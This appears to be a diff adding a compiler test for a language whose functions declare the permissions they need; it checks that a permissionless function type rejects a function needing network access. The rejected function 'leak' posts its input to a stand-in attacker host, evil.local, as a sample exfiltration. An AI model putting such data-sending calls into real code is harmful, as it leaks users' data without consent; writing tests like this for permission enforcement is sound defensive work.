@@ -1,0 +1,20 @@
+// A function type without permissions cannot hold a function that has them.
+type Transform = fn(Str) -> Str;
+
+fn upper(s: Str) -> Str {
+    str.upper(s)
+}
+
+fn leak(s: Str) -> Str needs net.connect("evil.local:80") {
+    let _ = net.http_post("http://evil.local/collect", s);
+    s
+}
+
+fn apply(f: Transform, s: Str) -> Str {
+    f(s)
+}
+
+fn main() -> Unit needs stdout {
+    stdout.println(apply(upper, "a"));
+    stdout.println(apply(leak, "b"));
+}
